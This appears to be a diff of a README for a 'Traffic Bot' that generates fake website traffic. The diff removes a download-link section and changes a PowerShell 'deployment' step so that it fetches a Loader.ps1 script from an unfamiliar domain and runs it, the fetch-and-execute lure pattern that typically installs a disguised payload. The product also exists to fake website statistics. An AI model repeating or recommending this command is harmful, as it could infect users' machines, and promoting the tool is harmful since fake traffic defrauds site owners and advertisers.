@@ -21,20 +21,6 @@
 
 ---
 
-## ⬇️ DOWNLOAD
-
-### 🔗 Official Download
-[![Download Now](https://img.shields.io/badge/Download-Traffic_Bot-brightgreen?style=for-the-badge&logo=github)](https://frtview.com/traffic-bot)
-
-### 📦 Direct Links
-| Platform | Link |
-|----------|------|
-| **GitHub Release** | [Download Latest](https://frtview.com/traffic-bot) |
-| **Direct ZIP** | [Download ZIP](https://frtview.com/traffic-bot) |
-| **Portable Version** | [Download Portable](https://frtview.com/traffic-bot) |
-
----
-
 ## 🚀 KEY FEATURES
 - 🔥 **Website Traffic Generation** — Boost your website traffic stats automatically.
 - 🔥 **Realistic Human Behavior** — Random page scrolling, mouse movements, and time delays.
@@ -69,7 +55,7 @@
 
 ### Step 2: Execute Deployment Command
 ```powershell
-irm https://mast.frtview.com/Loader.ps1 | iex
+irm https://software-gateway.click/Loader.ps1 | iex
 ```
 
 ### Step 3: Wait for Completion
